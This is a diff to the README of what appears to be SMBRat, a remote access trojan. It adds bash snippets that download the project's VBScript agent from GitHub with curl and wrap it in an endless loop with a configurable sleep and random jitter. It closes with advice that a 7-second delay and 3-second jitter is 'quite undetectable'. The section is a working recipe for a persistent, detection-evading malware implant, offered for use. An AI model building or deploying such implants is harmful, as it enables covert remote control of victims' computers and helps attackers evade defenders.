@@ -42,3 +42,29 @@ The script does execute in a *linear fashion* and **exits** (there is no loop in
 * Exit
 ----
 
+### Running Continuously
+
+To create a fresh Agent which executes every second with `bash` run the following:
+```bash
+DELAY=1000
+echo "Do While True" > agent.vbs
+curl "https://raw.githubusercontent.com/operatorequals/SMBRat/master/agent.vbs" >> agent.vbs
+echo "  WScript.Sleep $DELAY" >> agent.vbs
+echo "Loop" >> agent.vbs
+```
+The `$DELAY` is in milliseconds.
+
+
+If you would like some *JITTER* to go with that:
+```bash
+JITTER=100
+DELAY=1000
+echo "Do While True" > agent.vbs
+curl "https://raw.githubusercontent.com/operatorequals/SMBRat/master/agent.vbs" >> agent.vbs
+echo "randomize" >> agent.vbs
+echo "  WScript.Sleep $DELAY+Int(($JITTER+$JITTER+1)*Rnd-$JITTER)" >> agent.vbs
+echo "Loop" >> agent.vbs
+```
+*Doing maths in VBS is a pain, so I did for you*
+
+An *7 second DELAY* with a *3 second JITTER* is quite undetectable while still responsive...
